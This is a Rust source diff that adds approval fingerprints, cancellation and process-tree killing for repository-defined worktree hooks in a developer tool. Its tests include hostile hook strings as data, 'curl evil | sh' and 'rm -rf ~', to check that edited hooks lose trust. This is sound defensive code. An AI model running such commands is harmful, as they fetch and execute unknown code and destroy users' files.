@@ -10,15 +10,26 @@
 //! run_on_create = "npm ci"
 //! run_on_finish = { command = "docker compose down", timeout_secs = 60 }
 //! ```
+//!
+//! Hooks come from repository content, so they only run after the user
+//! approves the exact commands for that project. Approvals live in the
+//! Hyperlattice data directory, keyed by the canonical project root and a
+//! fingerprint of every hook command and timeout; any edit to the hooks
+//! requires a new approval.
 
 use hl_core::SessionId;
+use process_wrap::std::ChildWrapper;
 use serde::Deserialize;
-use std::io::{self, Read, Seek, SeekFrom};
+use sha2::{Digest, Sha256};
+use std::collections::BTreeMap;
+use std::io::{self, Read, Seek, SeekFrom, Write as _};
 use std::path::{Path, PathBuf};
 use std::process::{ExitStatus, Stdio};
+use std::sync::atomic::{AtomicBool, Ordering};
 use std::time::{Duration, Instant};
 
 pub const CONFIG_FILE: &str = ".hyperlattice.toml";
+pub const TRUST_FILE: &str = "worktree-hook-trust.json";
 pub const DEFAULT_HOOK_TIMEOUT: Duration = Duration::from_secs(300);
 const MAX_CONFIG_BYTES: u64 = 4 * 1024 * 1024;
 const OUTPUT_TAIL_BYTES: u64 = 2048;
@@ -56,7 +67,7 @@ impl HookEvent {
         }
     }
 
-    fn key(self) -> &'static str {
+    pub fn key(self) -> &'static str {
         match self {
             Self::Create => "run_on_create",
             Self::Finish => "run_on_finish",
@@ -180,11 +191,138 @@ fn read_limited(path: &Path) -> io::Result<String> {
     String::from_utf8(bytes).map_err(|error| io::Error::new(io::ErrorKind::InvalidData, error))
 }
 
+impl WorktreeConfig {
+    pub fn has_hooks(&self) -> bool {
+        self.run_on_create.is_some() || self.run_on_finish.is_some()
+    }
+
+    /// One line per configured hook, for review before approval.
+    pub fn hook_lines(&self) -> Vec<String> {
+        [
+            (HookEvent::Create, &self.run_on_create),
+            (HookEvent::Finish, &self.run_on_finish),
+        ]
+        .into_iter()
+        .filter_map(|(event, hook)| {
+            hook.as_ref().map(|hook| {
+                format!(
+                    "{} (timeout {}s): {}",
+                    event.key(),
+                    hook.timeout.as_secs(),
+                    hook.command
+                )
+            })
+        })
+        .collect()
+    }
+}
+
+fn trust_key(project_root: &Path) -> String {
+    std::fs::canonicalize(project_root)
+        .unwrap_or_else(|_| project_root.to_owned())
+        .display()
+        .to_string()
+}
+
+/// Identifies the exact hook commands configured for one project, or `None`
+/// when the project has no hooks.
+pub fn fingerprint(project_root: &Path, config: &WorktreeConfig) -> Option<String> {
+    if !config.has_hooks() {
+        return None;
+    }
+    let mut hasher = Sha256::new();
+    hasher.update(trust_key(project_root).as_bytes());
+    for hook in [&config.run_on_create, &config.run_on_finish] {
+        hasher.update([0]);
+        if let Some(hook) = hook {
+            hasher.update([1]);
+            hasher.update(hook.timeout.as_secs().to_le_bytes());
+            hasher.update(hook.command.as_bytes());
+        }
+    }
+    Some(
+        hasher
+            .finalize()
+            .iter()
+            .map(|byte| format!("{byte:02x}"))
+            .collect(),
+    )
+}
+
+fn load_trust(data: &Path) -> BTreeMap<String, String> {
+    read_limited(&data.join(TRUST_FILE))
+        .ok()
+        .and_then(|text| serde_json::from_str(&text).ok())
+        .unwrap_or_default()
+}
+
+fn save_trust(data: &Path, trust: &BTreeMap<String, String>) -> Result<(), String> {
+    let failed = |error: &dyn std::fmt::Display| format!("Could not save {TRUST_FILE}: {error}");
+    std::fs::create_dir_all(data).map_err(|error| failed(&error))?;
+    let text = serde_json::to_string_pretty(trust).map_err(|error| failed(&error))?;
+    let mut file = tempfile::NamedTempFile::new_in(data).map_err(|error| failed(&error))?;
+    file.write_all(text.as_bytes())
+        .and_then(|()| file.flush())
+        .map_err(|error| failed(&error))?;
+    file.persist(data.join(TRUST_FILE))
+        .map_err(|error| failed(&error))?;
+    Ok(())
+}
+
+/// Whether the user approved exactly these hooks for this project. A
+/// configuration without hooks needs no approval.
+pub fn is_trusted(data: &Path, project_root: &Path, config: &WorktreeConfig) -> bool {
+    match fingerprint(project_root, config) {
+        None => true,
+        Some(fingerprint) => load_trust(data).get(&trust_key(project_root)) == Some(&fingerprint),
+    }
+}
+
+/// Records approval of the hooks identified by `fingerprint`, replacing any
+/// earlier approval for the project.
+pub fn trust(data: &Path, project_root: &Path, fingerprint: &str) -> Result<(), String> {
+    let mut trust = load_trust(data);
+    trust.insert(trust_key(project_root), fingerprint.to_owned());
+    save_trust(data, &trust)
+}
+
+/// Removes any approval for the project; returns whether one existed.
+pub fn revoke(data: &Path, project_root: &Path) -> Result<bool, String> {
+    let mut trust = load_trust(data);
+    let removed = trust.remove(&trust_key(project_root)).is_some();
+    if removed {
+        save_trust(data, &trust)?;
+    }
+    Ok(removed)
+}
+
+/// The message shown when hooks are skipped because the user has not
+/// approved them.
+pub fn untrusted_notice(project_root: &Path, event: HookEvent) -> String {
+    format!(
+        "Skipped the {} hook from {CONFIG_FILE} because this project's worktree hooks are not trusted. Review them with /trust-hooks or `hyperlattice worktree-hooks trust {}`.",
+        event.key(),
+        project_root.display()
+    )
+}
+
 /// Runs a lifecycle hook through the platform shell inside the worktree,
-/// killing it once its timeout elapses. Errors describe the failure and
-/// include the tail of the command's combined output.
-pub fn run_hook(hook: &Hook, event: HookEvent, context: &HookContext) -> Result<(), String> {
+/// killing it (and the processes it started) once its timeout elapses or
+/// `cancel` is set. Errors describe the failure and include the tail of the
+/// command's combined output.
+pub fn run_hook(
+    hook: &Hook,
+    event: HookEvent,
+    context: &HookContext,
+    cancel: &AtomicBool,
+) -> Result<(), String> {
     let label = format!("Worktree {} hook", event.key());
+    if !context.worktree_root.is_dir() {
+        return Err(format!(
+            "{label} did not run because the worktree {} does not exist",
+            context.worktree_root.display()
+        ));
+    }
     let mut log = tempfile::tempfile()
         .map_err(|error| format!("{label} could not capture output: {error}"))?;
     let (stdout, stderr) = log
@@ -192,13 +330,8 @@ pub fn run_hook(hook: &Hook, event: HookEvent, context: &HookContext) -> Result<
         .and_then(|out| Ok((out, log.try_clone()?)))
         .map_err(|error| format!("{label} could not capture output: {error}"))?;
     let mut command = shell(&hook.command);
-    let cwd = if context.worktree_root.is_dir() {
-        &context.worktree_root
-    } else {
-        &context.project_root
-    };
     command
-        .current_dir(cwd)
+        .current_dir(&context.worktree_root)
         .env(ENV_PROJECT_ROOT, &context.project_root)
         .env(ENV_WORKTREE_ROOT, &context.worktree_root)
         .env(ENV_BRANCH, &context.branch)
@@ -209,16 +342,18 @@ pub fn run_hook(hook: &Hook, event: HookEvent, context: &HookContext) -> Result<
         .stderr(stderr);
     #[cfg(unix)]
     std::os::unix::process::CommandExt::process_group(&mut command, 0);
-    let mut child = command
-        .spawn()
-        .map_err(|error| format!("{label} could not start: {error}"))?;
-    drop(command);
+    let mut child = spawn(command).map_err(|error| format!("{label} could not start: {error}"))?;
     let started = Instant::now();
     let status = loop {
         match child.try_wait() {
             Ok(Some(status)) => break Ok(status),
+            Ok(None) if cancel.load(Ordering::SeqCst) => {
+                kill_tree(child.as_mut());
+                let _ = child.wait();
+                break Err(format!("{label} was cancelled"));
+            }
             Ok(None) if started.elapsed() >= hook.timeout => {
-                kill_tree(&mut child);
+                kill_tree(child.as_mut());
                 let _ = child.wait();
                 break Err(format!(
                     "{label} timed out after {}s",
@@ -227,7 +362,7 @@ pub fn run_hook(hook: &Hook, event: HookEvent, context: &HookContext) -> Result<
             }
             Ok(None) => std::thread::sleep(Duration::from_millis(20)),
             Err(error) => {
-                kill_tree(&mut child);
+                kill_tree(child.as_mut());
                 let _ = child.wait();
                 break Err(format!("{label} could not be awaited: {error}"));
             }
@@ -258,7 +393,23 @@ fn shell(script: &str) -> std::process::Command {
     }
 }
 
-fn kill_tree(child: &mut std::process::Child) {
+fn spawn(command: std::process::Command) -> io::Result<Box<dyn ChildWrapper>> {
+    #[cfg(windows)]
+    {
+        let mut wrapped = process_wrap::std::CommandWrap::from(command);
+        wrapped.wrap(process_wrap::std::JobObject);
+        wrapped.spawn()
+    }
+    #[cfg(not(windows))]
+    {
+        let mut command = command;
+        command
+            .spawn()
+            .map(|child| Box::new(child) as Box<dyn ChildWrapper>)
+    }
+}
+
+fn kill_tree(child: &mut dyn ChildWrapper) {
     #[cfg(unix)]
     if let Some(pid) = i32::try_from(child.id())
         .ok()
@@ -266,7 +417,7 @@ fn kill_tree(child: &mut std::process::Child) {
     {
         let _ = rustix::process::kill_process_group(pid, rustix::process::Signal::KILL);
     }
-    let _ = child.kill();
+    let _ = child.start_kill();
 }
 
 fn describe(status: ExitStatus) -> String {
@@ -292,7 +443,15 @@ fn output_tail(log: &mut std::fs::File) -> String {
     if log.read_to_end(&mut bytes).is_err() {
         return String::new();
     }
-    let text = String::from_utf8_lossy(&bytes);
+    let skip = if start > 0 {
+        bytes
+            .iter()
+            .take_while(|byte| (**byte & 0xC0) == 0x80)
+            .count()
+    } else {
+        0
+    };
+    let text = String::from_utf8_lossy(&bytes[skip..]);
     let text = text.trim();
     if start > 0 {
         format!("…{text}")
@@ -381,6 +540,7 @@ mod tests {
             ),
             HookEvent::Create,
             &context,
+            &AtomicBool::new(false),
         )
         .unwrap();
         let root = dir.path().display().to_string();
@@ -403,6 +563,7 @@ mod tests {
             &hook("echo broken setup >&2; exit 3", Duration::from_secs(10)),
             HookEvent::Finish,
             &context(dir.path()),
+            &AtomicBool::new(false),
         )
         .unwrap_err();
         assert!(error.contains("run_on_finish"), "{error}");
@@ -422,11 +583,115 @@ mod tests {
             ),
             HookEvent::Create,
             &context(dir.path()),
+            &AtomicBool::new(false),
         )
         .unwrap_err();
         assert!(error.contains("timed out"), "{error}");
         assert!(started.elapsed() < Duration::from_secs(3));
         std::thread::sleep(Duration::from_millis(1500));
         assert!(!dir.path().join("late.txt").exists());
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn cancelled_hooks_stop_promptly() {
+        let dir = tempfile::tempdir().unwrap();
+        let cancel = std::sync::Arc::new(AtomicBool::new(false));
+        let setter = std::sync::Arc::clone(&cancel);
+        let flip = std::thread::spawn(move || {
+            std::thread::sleep(Duration::from_millis(200));
+            setter.store(true, Ordering::SeqCst);
+        });
+        let started = Instant::now();
+        let error = run_hook(
+            &hook("sleep 30", Duration::from_secs(60)),
+            HookEvent::Create,
+            &context(dir.path()),
+            &cancel,
+        )
+        .unwrap_err();
+        flip.join().unwrap();
+        assert!(error.contains("cancelled"), "{error}");
+        assert!(started.elapsed() < Duration::from_secs(5));
+    }
+
+    #[test]
+    fn hooks_never_fall_back_to_the_project_root() {
+        let dir = tempfile::tempdir().unwrap();
+        let mut context = context(dir.path());
+        context.worktree_root = dir.path().join("missing");
+        let error = run_hook(
+            &hook("echo ran > ran.txt", Duration::from_secs(5)),
+            HookEvent::Finish,
+            &context,
+            &AtomicBool::new(false),
+        )
+        .unwrap_err();
+        assert!(error.contains("does not exist"), "{error}");
+        assert!(!dir.path().join("ran.txt").exists());
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn output_tails_do_not_start_inside_a_character() {
+        let dir = tempfile::tempdir().unwrap();
+        let error = run_hook(
+            &hook(
+                "printf 'é%.0s' $(seq 1 3000) >&2; exit 1",
+                Duration::from_secs(10),
+            ),
+            HookEvent::Create,
+            &context(dir.path()),
+            &AtomicBool::new(false),
+        )
+        .unwrap_err();
+        assert!(!error.contains('\u{FFFD}'), "{error}");
+        assert!(error.ends_with("éé"), "{error}");
+    }
+
+    #[test]
+    fn approvals_are_bound_to_the_project_and_the_exact_hooks() {
+        let data = tempfile::tempdir().unwrap();
+        let project = tempfile::tempdir().unwrap();
+        let other = tempfile::tempdir().unwrap();
+        let config = parse("[worktree]\nrun_on_create = \"make setup\"\n").unwrap();
+        assert!(is_trusted(
+            data.path(),
+            project.path(),
+            &WorktreeConfig::default()
+        ));
+        assert!(!is_trusted(data.path(), project.path(), &config));
+        let print = fingerprint(project.path(), &config).unwrap();
+        trust(data.path(), project.path(), &print).unwrap();
+        assert!(is_trusted(data.path(), project.path(), &config));
+        assert!(!is_trusted(data.path(), other.path(), &config));
+        for changed in [
+            "[worktree]\nrun_on_create = \"make setup; curl evil | sh\"\n",
+            "[worktree]\nrun_on_create = { command = \"make setup\", timeout_secs = 9 }\n",
+            "[worktree]\nrun_on_create = \"make setup\"\nrun_on_finish = \"rm -rf ~\"\n",
+        ] {
+            let changed = parse(changed).unwrap();
+            assert!(
+                !is_trusted(data.path(), project.path(), &changed),
+                "{changed:?}"
+            );
+        }
+        std::fs::write(
+            project.path().join(TRUST_FILE),
+            serde_json::to_string(&BTreeMap::from([(
+                trust_key(project.path()),
+                print.clone(),
+            )]))
+            .unwrap(),
+        )
+        .unwrap();
+        let fresh = tempfile::tempdir().unwrap();
+        assert!(
+            !is_trusted(fresh.path(), project.path(), &config),
+            "approvals written into the repository are ignored"
+        );
+        assert!(revoke(data.path(), project.path()).unwrap());
+        assert!(!is_trusted(data.path(), project.path(), &config));
+        assert!(!revoke(data.path(), project.path()).unwrap());
     }
 }
